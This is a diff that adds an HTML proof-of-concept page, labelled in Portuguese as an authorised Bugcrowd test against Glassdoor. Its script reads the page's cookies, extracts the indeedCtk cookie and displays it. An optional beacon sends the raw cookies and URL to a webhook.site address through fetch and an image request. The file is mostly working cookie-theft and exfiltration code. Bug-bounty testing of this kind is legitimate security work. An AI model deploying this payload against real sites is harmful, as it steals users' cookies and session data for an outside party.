@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>glassdoor cookie probe</title>
+<style>
+  body{font-family:monospace;background:#111;color:#0f0;padding:16px;word-break:break-all}
+  h1{font-size:16px;color:#fff} .box{border:1px solid #0f0;padding:12px;margin:8px 0}
+  .hit{color:#ff0;font-size:18px} .none{color:#888}
+</style>
+</head>
+<body>
+<h1>Cookie probe (PoC autorizado — Bugcrowd glassdoor-ogbb)</h1>
+<div class="box">
+  <div>URL: <span id="u"></span></div>
+  <div>document.cookie bruto:</div>
+  <div id="raw" class="none">(lendo...)</div>
+</div>
+<div class="box">
+  <div>indeedCtk capturado:</div>
+  <div id="ctk" class="none">(aguardando)</div>
+</div>
+<div class="box">
+  <div>Beacon (opcional) status: <span id="beacon">—</span></div>
+</div>
+<script>
+  // === CONFIG: cole aqui sua URL do webhook.site para receber o valor mesmo sem olhar a tela ===
+  var BEACON = ""; // ex: "https://webhook.site/SEU-UUID"  (deixe "" para não enviar)
+
+  document.getElementById('u').textContent = location.href;
+  var raw = document.cookie || "";
+  var rawEl = document.getElementById('raw');
+  rawEl.textContent = raw || "(vazio)";
+  rawEl.className = raw ? "" : "none";
+
+  // extrai indeedCtk
+  var m = /(?:^|;\s*)indeedCtk=([^;]+)/.exec(raw);
+  var ctkEl = document.getElementById('ctk');
+  if (m) {
+    ctkEl.textContent = decodeURIComponent(m[1]);
+    ctkEl.className = "hit";
+    document.title = "LEAK indeedCtk";
+  } else {
+    ctkEl.textContent = "(não presente neste contexto)";
+  }
+
+  // beacon opcional: manda o cookie para o webhook.site para registro fora da tela
+  if (BEACON) {
+    try {
+      fetch(BEACON + "?leak=" + encodeURIComponent(raw) + "&href=" + encodeURIComponent(location.href),
+            {mode:"no-cors"});
+      // também via imagem (fallback)
+      new Image().src = BEACON + "/px?c=" + encodeURIComponent(raw);
+      document.getElementById('beacon').textContent = "enviado";
+    } catch(e){ document.getElementById('beacon').textContent = "falhou: "+e; }
+  }
+</script>
+</body>
+</html>
